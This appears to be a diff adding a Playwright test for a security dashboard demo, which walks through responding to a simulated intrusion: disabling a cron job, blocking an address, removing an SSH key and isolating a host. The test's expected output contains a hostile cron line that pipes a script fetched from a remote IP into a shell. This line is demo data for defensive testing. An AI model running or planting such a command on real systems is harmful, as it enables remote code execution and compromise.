@@ -352,6 +352,55 @@ test('signs of a break-in are listed by minion, accepted, and Falco is set up an
   await expect(page.getByRole('note', { name: 'Integrity' })).toContainText('1 critical or worse')
 })
 
+test('a break-in is dealt with from its findings: a cron job disabled and accepted, a minion isolated and let back', async ({ page }) => {
+  await openDemo(page, '/integrity')
+  const db = page.getByRole('list', { name: 'Findings on db-01' })
+  // a finding that's gone has nothing left to act on
+  await expect(db.getByRole('listitem').filter({ hasText: 'A program runs from a temporary directory' }).getByRole('button', { name: /^Kill process/ })).toHaveCount(0)
+
+  // confirm first, see the script, then what it did, and accept the finding
+  await page.getByRole('button', { name: 'Disable job: New cron job on db-01' }).click()
+  await expect(page.getByRole('heading', { name: 'Disable job on db-01' })).toBeVisible()
+  await page.getByText('The script it runs').click()
+  await expect(page.getByText("C='curl -fsSL http://185.220.101.7/u.sh | sh'")).toBeVisible()
+  await page.getByRole('button', { name: 'Disable job', exact: true }).click()
+  await expect(page.getByRole('status')).toContainText('commented out the job in /var/spool/cron/crontabs/root')
+  await page.getByRole('button', { name: 'Accept finding' }).click()
+  await expect(page.getByText('Accepted.')).toBeVisible()
+  await page.getByRole('button', { name: 'Done' }).click()
+  await expect(db.getByRole('listitem')).toHaveCount(3)
+
+  // a login from abroad: block where it came from (root isn't locked from here)
+  const login = db.getByRole('listitem').filter({ hasText: 'Login from a new place' })
+  await expect(login.getByRole('button', { name: /^Lock account/ })).toHaveCount(0)
+  await login.getByRole('button', { name: /^Block address/ }).click()
+  await page.getByRole('button', { name: 'Block address', exact: true }).click()
+  await expect(page.getByRole('status')).toContainText('dropping everything from 185.220.101.7')
+  await page.getByRole('button', { name: 'Done' }).click()
+
+  // web-02's new account: lock it, take its key out
+  await expect(page.getByRole('button', { name: 'Lock account: New account that can log in on web-02' })).toBeVisible()
+  await page.getByRole('button', { name: 'Remove key: New authorized SSH key on web-02' }).click()
+  await expect(page.getByText('Takes the key ending P9sW2xQe7uJ0aB5n out of /home/tmpadmin/.ssh/authorized_keys')).toBeVisible()
+  await page.getByRole('button', { name: 'Cancel' }).click()
+
+  // cut db-01 off from everything but the master, then let it back from the Minions tab
+  await page.getByRole('button', { name: 'Isolate db-01' }).click()
+  await page.getByRole('button', { name: 'Isolate', exact: true }).click()
+  await expect(page.getByRole('status')).toContainText('isolated: only the master')
+  await page.getByRole('button', { name: 'Done' }).click()
+  await page.getByRole('button', { name: 'Minions', exact: true }).click()
+  await page.getByRole('combobox', { name: 'Act on db-01' }).selectOption('unisolate')
+  await page.getByRole('button', { name: 'Lift isolation', exact: true }).click()
+  await expect(page.getByRole('status')).toContainText('isolation lifted')
+  await page.getByRole('button', { name: 'Done' }).click()
+
+  // and from a serious Falco alert
+  await page.getByRole('button', { name: 'Falco', exact: true }).click()
+  await page.getByRole('button', { name: 'Isolate db-01: Outbound Connection to C2 Servers' }).click()
+  await expect(page.getByRole('heading', { name: 'Isolate on db-01' })).toBeVisible()
+})
+
 test('the vulnerability trend shows each day on hover', async ({ page }) => {
   await openDemo(page, '/vulnerabilities')
   const chart = page.getByRole('img', { name: /^Vulnerabilities over \d+ days/ })
